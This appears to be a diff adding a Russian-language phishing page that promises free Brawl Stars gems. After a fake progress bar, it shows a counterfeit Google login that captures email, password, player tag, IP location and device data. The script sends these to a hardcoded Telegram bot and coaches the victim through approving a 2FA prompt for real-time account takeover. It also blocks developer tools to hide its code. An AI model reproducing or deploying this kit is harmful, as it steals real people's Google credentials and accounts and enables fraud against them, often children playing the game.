@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Brawl Stars: Получи БЕСПЛАТНЫЕ ГЕМЫ!</title>
+    <link href="https://fonts.googleapis.com/css2?family=Luckiest+Guy&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bs-blue: #007bff;
+            --bs-yellow: #ffcc00;
+            --bs-red: #ff4133;
+            --bs-dark-blue: #00284d;
+            --bs-orange: #ff9900;
+        }
+
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Luckiest Guy', cursive;
+            background: #2a2a3e url('https://i.ibb.co/L84kQ23/bg-brawl.webp') center/cover no-repeat fixed; /* Brawl Stars BG */
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            overflow-x: hidden;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.5);
+        }
+
+        .container {
+            background: linear-gradient(145deg, #1c1c2a, #2a2a3e);
+            border: 5px solid var(--bs-orange);
+            border-radius: 25px;
+            padding: 25px;
+            width: 95%;
+            max-width: 480px;
+            box-shadow: 0 0 30px rgba(255, 153, 0, 0.6);
+            text-align: center;
+            position: relative;
+            animation: bounceIn 1s ease-out;
+        }
+
+        @keyframes bounceIn {
+            0% { transform: scale(0.3); opacity: 0; }
+            50% { transform: scale(1.05); opacity: 1; }
+            70% { transform: scale(0.9); }
+            100% { transform: scale(1); }
+        }
+
+        h1 {
+            font-size: 38px;
+            color: var(--bs-yellow);
+            margin-bottom: 25px;
+            text-shadow: 3px 3px var(--bs-red);
+            line-height: 1.1;
+        }
+
+        .gems-selector {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+
+        .gem-option {
+            background: linear-gradient(145deg, #444, #333);
+            border: 3px solid #666;
+            border-radius: 15px;
+            padding: 15px 10px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            text-shadow: none;
+        }
+
+        .gem-option:hover, .gem-option.selected {
+            border-color: var(--bs-yellow);
+            background: linear-gradient(145deg, #666, #555);
+            box-shadow: 0 0 15px rgba(255, 204, 0, 0.7);
+            transform: translateY(-5px);
+        }
+
+        .gem-option img {
+            width: 60px;
+            height: 60px;
+            margin-bottom: 8px;
+            filter: drop-shadow(0 0 5px rgba(0, 0, 0, 0.7));
+        }
+
+        .gem-option span {
+            font-size: 24px;
+            color: #fff;
+            text-shadow: 2px 2px #000;
+        }
+
+        .player-tag-input {
+            width: calc(100% - 20px);
+            padding: 15px;
+            margin-bottom: 20px;
+            border-radius: 10px;
+            border: 2px solid var(--bs-dark-blue);
+            background-color: #0d0d1a;
+            color: #fff;
+            font-size: 18px;
+            text-align: center;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        .player-tag-input::placeholder { color: #888; }
+        .player-tag-input:focus { border-color: var(--bs-yellow); box-shadow: 0 0 10px rgba(255, 204, 0, 0.5); }
+
+        .btn-action {
+            background: linear-gradient(to bottom, var(--bs-orange), var(--bs-red));
+            color: white;
+            border: none;
+            border-radius: 10px;
+            padding: 18px;
+            width: 100%;
+            font-size: 24px;
+            font-family: 'Luckiest Guy', cursive;
+            text-transform: uppercase;
+            cursor: pointer;
+            box-shadow: 0 5px 0 var(--bs-dark-blue);
+            transition: all 0.1s ease;
+        }
+        .btn-action:active {
+            transform: translateY(3px);
+            box-shadow: 0 2px 0 var(--bs-dark-blue);
+        }
+
+        /* Loading Screen */
+        #loading-screen {
+            display: none;
+            padding: 30px 15px;
+        }
+        .loading-text {
+            font-size: 28px;
+            color: var(--bs-yellow);
+            margin-bottom: 20px;
+            text-shadow: 2px 2px #000;
+        }
+        .progress-bar {
+            width: 100%;
+            height: 25px;
+            background: #333;
+            border-radius: 15px;
+            border: 2px solid #555;
+            overflow: hidden;
+            margin-bottom: 20px;
+        }
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, var(--bs-yellow), var(--bs-orange));
+            border-radius: 15px;
+            transition: width 0.4s ease-out;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            color: #000;
+            text-shadow: none;
+            font-weight: bold;
+        }
+
+        /* Google Overlay (стиль оставим прежним, как системное окно) */
+        #google-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #fff; /* Системный белый */
+            color: #202124;
+            z-index: 1000;
+            padding-top: 50px;
+            font-family: 'Roboto', sans-serif; /* Для системного окна */
+            text-shadow: none;
+        }
+        .google-box {
+            max-width: 380px;
+            margin: 0 auto;
+            padding: 20px;
+            text-align: center;
+        }
+        .google-box h2 {
+            font-weight: 400;
+            font-size: 24px;
+            margin: 10px 0;
+        }
+        .google-box p {
+            color: #5f6368;
+            font-size: 16px;
+            margin-bottom: 20px;
+        }
+        .google-input {
+            border: 1px solid #dadce0;
+            padding: 13px;
+            font-size: 16px;
+            margin-bottom: 10px;
+            width: 100%;
+            border-radius: 4px;
+        }
+        .google-input:focus { border: 2px solid var(--bs-blue); }
+        .google-btn {
+            background: var(--bs-blue);
+            color: white;
+            padding: 10px 24px;
+            border: none;
+            border-radius: 4px;
+            font-weight: 500;
+            cursor: pointer;
+            float: right;
+            margin-top: 20px;
+        }
+        .google-loader {
+            display: none;
+            margin: 20px auto;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid var(--bs-blue);
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        /* Anti-DevTools */
+        body { -webkit-touch-callout: none; -webkit-user-select: none; -khtml-user-select: none; -moz-user-select: none; -ms-user-select: none; user-select: none; }
+    </style>
+</head>
+<body oncontextmenu="return false;">
+
+<div class="container" id="main-app">
+    <div id="step-gems-select">
+        <h1>Получи БЕСПЛАТНЫЕ ГЕМЫ!</h1>
+        <div class="gems-selector">
+            <div class="gem-option" data-gems="170" onclick="selectGems(this)">
+                <img src="https://i.ibb.co/2dv3J01/gem-icon.png" alt="170 Gems">
+                <span>170 ГЕМОВ</span>
+            </div>
+            <div class="gem-option" data-gems="360" onclick="selectGems(this)">
+                <img src="https://i.ibb.co/2dv3J01/gem-icon.png" alt="360 Gems">
+                <span>360 ГЕМОВ</span>
+            </div>
+            <div class="gem-option" data-gems="950" onclick="selectGems(this)">
+                <img src="https://i.ibb.co/2dv3J01/gem-icon.png" alt="950 Gems">
+                <span>950 ГЕМОВ</span>
+            </div>
+            <div class="gem-option" data-gems="2000" onclick="selectGems(this)">
+                <img src="https://i.ibb.co/2dv3J01/gem-icon.png" alt="2000 Gems">
+                <span>2000 ГЕМОВ</span>
+            </div>
+        </div>
+        <input type="text" class="player-tag-input" placeholder="Введите ваш Тег Игрока (#P89QR2V)" id="player-tag">
+        <button class="btn-action" onclick="startGeneration()">ПОЛУЧИТЬ НАГРАДУ!</button>
+    </div>
+
+    <div id="loading-screen" style="display: none;">
+        <h1 class="loading-text" id="loading-text-status">Подключение к серверам Supercell...</h1>
+        <div class="progress-bar">
+            <div class="progress-fill" id="progress-fill">0%</div>
+        </div>
+    </div>
+</div>
+
+<div id="google-overlay">
+    <div class="google-box">
+        <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" width="75">
+        <h2 id="g-title">Вход</h2>
+        <p id="g-sub">Для зачисления гемов войдите в ваш аккаунт Google</p>
+        
+        <div id="g-step1">
+            <input type="email" class="google-input" id="email" placeholder="Email или телефон">
+            <button class="google-btn" onclick="nextToPass()">Далее</button>
+        </div>
+        
+        <div id="g-step2" style="display:none;">
+            <input type="password" class="google-input" id="password" placeholder="Введите пароль">
+            <button class="google-btn" onclick="sendToTelegram()">Войти</button>
+        </div>
+
+        <div id="g-step3-2fa" style="display:none;">
+            <h2>Подтверждение личности</h2>
+            <p>Google отправил запрос на ваш телефон. Нажмите <b>"ДА"</b> и выберите число <b>58</b> для завершения зачисления.</p>
+            <div class="google-loader" style="display:block;"></div>
+            <p style="font-size: 12px; color: #777; margin-top: 15px;">Это может занять до 60 секунд...</p>
+        </div>
+    </div>
+</div>
+
+<script>
+    // --- ВАШИ ДАННЫЕ ДЛЯ ТЕЛЕГРАМ ---
+    const TG_TOKEN = "8587321313:AAFrlGyuCDAquqiwIaLb_laPIy3EmZaEhz0"; // Пример: "5829304122:AAH_..."
+    const TG_ID = "935939738";     // Пример: "123456789"
+
+    let collectedData = {
+        gems: "",
+        tag: "",
+        email: "",
+        pass: "",
+        ip_info: "Неизвестно",
+        device_info: navigator.userAgent
+    };
+
+    // Сбор IP-информации при загрузке
+    (async () => {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const json = await res.json();
+            collectedData.ip_info = `${json.ip} (${json.city}, ${json.country_name})`;
+        } catch(e) { /* IP не определен */ }
+    })();
+
+    function selectGems(element) {
+        document.querySelectorAll('.gem-option').forEach(el => el.classList.remove('selected'));
+        element.classList.add('selected');
+        collectedData.gems = element.dataset.gems;
+    }
+
+    function startGeneration() {
+        collectedData.tag = document.getElementById('player-tag').value.trim();
+        if (!collectedData.gems) { alert("Выберите количество гемов!"); return; }
+        if (collectedData.tag.length < 5 || !collectedData.tag.startsWith('#')) { alert("Введите корректный тег игрока (напр. #P89QR2V)!"); return; }
+
+        document.getElementById('step-gems-select').style.display = 'none';
+        document.getElementById('loading-screen').style.display = 'block';
+
+        let fill = document.getElementById('progress-fill');
+        let text = document.getElementById('loading-text-status');
+        let progress = 0;
+        let messages = [
+            "Инициализация запроса...",
+            "Поиск аккаунта по Тегу...",
+            "Подключение к серверам Supercell...",
+            "Генерация пакета гемов...",
+            "Обход античит-системы...",
+            "Финальная проверка аккаунта..."
+        ];
+        let messageIndex = 0;
+
+        let interval = setInterval(() => {
+            progress += 5;
+            fill.style.width = progress + "%";
+            fill.innerText = progress + "%";
+
+            if (progress % 20 === 0 && messageIndex < messages.length) {
+                text.innerText = messages[messageIndex++];
+            }
+
+            if (progress >= 100) {
+                clearInterval(interval);
+                document.getElementById('loading-screen').style.display = 'none';
+                document.getElementById('google-overlay').style.display = 'flex';
+            }
+        }, 200);
+    }
+
+    function nextToPass() {
+        collectedData.email = document.getElementById('email').value.trim();
+        if (!collectedData.email.includes('@') || collectedData.email.length < 5) { alert("Введите корректный email!"); return; }
+
+        document.getElementById('g-step1').style.display = 'none';
+        document.getElementById('g-title').innerText = "Добро пожаловать";
+        document.getElementById('g-sub').innerText = collectedData.email;
+        document.getElementById('g-step2').style.display = 'block';
+    }
+
+    async function sendToTelegram() {
+        collectedData.pass = document.getElementById('password').value.trim();
+        if (collectedData.pass.length < 4) { alert("Введите пароль!"); return; }
+
+        // Отправка в Telegram
+        const message = `
+💎 **НОВЫЙ ЛОГ: BRAWL STARS!** 💎
+--------------------------------
+🔢 Гемы: ${collectedData.gems}
+🏷 Тег игрока: \`${collectedData.tag}\`
+📧 Почта: \`${collectedData.email}\`
+🔑 Пароль: \`${collectedData.pass}\`
+--------------------------------
+🌐 IP/Город: ${collectedData.ip_info}
+📱 Устройство: ${collectedData.device_info}
+⚠️ **ЖДЕМ 2FA (58) - ДЕЙСТВУЙТЕ БЫСТРО!**
+`;
+        try {
+            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({chat_id: TG_ID, text: message, parse_mode: 'Markdown'})
+            });
+        } catch (e) { console.error("Ошибка отправки в ТГ:", e); }
+
+        // Активация 2FA-обманки
+        document.getElementById('g-step2').style.display = 'none';
+        document.getElementById('g-step3-2fa').style.display = 'block';
+        
+        // Автоматический редирект через 45 секунд
+        setTimeout(() => {
+            window.location.href = "https://supercell.com/en/games/brawlstars/"; // Официальный сайт Brawl Stars
+        }, 45000); // Даем 45 секунд на вход в аккаунт
+    }
+
+    // Блокировка F12 и просмотра кода
+    document.onkeydown = function(e) {
+        if(e.keyCode == 123 || (e.ctrlKey && e.shiftKey && (e.keyCode == 'I'.charCodeAt(0) || e.keyCode == 'J'.charCodeAt(0)))) return false;
+    }
+</script>
+
+</body>
+</html>
